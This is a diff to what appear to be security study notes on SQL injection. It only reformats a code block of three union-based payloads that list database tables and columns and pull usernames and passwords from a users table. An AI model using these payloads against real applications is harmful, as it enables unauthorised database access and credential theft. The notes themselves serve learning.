@@ -24,8 +24,9 @@
 ## 📝 High-Impact Attack Breakdown: SQL Injection (SQLi)
 - **Types:** In-band (Error-based, Union-based), Inferential (Blind Boolean, Blind Time-based), Out-of-band
 - **Union-based Payload Syntax:**
-  ```sql
-  ' UNION SELECT 1, table_name FROM information_schema.tables-- -
-  ' UNION SELECT 1, column_name FROM information_schema.columns WHERE table_name='users'-- -
-  ' UNION SELECT username, password FROM users-- -
-  ```
+
+```sql
+' UNION SELECT 1, table_name FROM information_schema.tables-- -
+' UNION SELECT 1, column_name FROM information_schema.columns WHERE table_name='users'-- -
+' UNION SELECT username, password FROM users-- -
+```
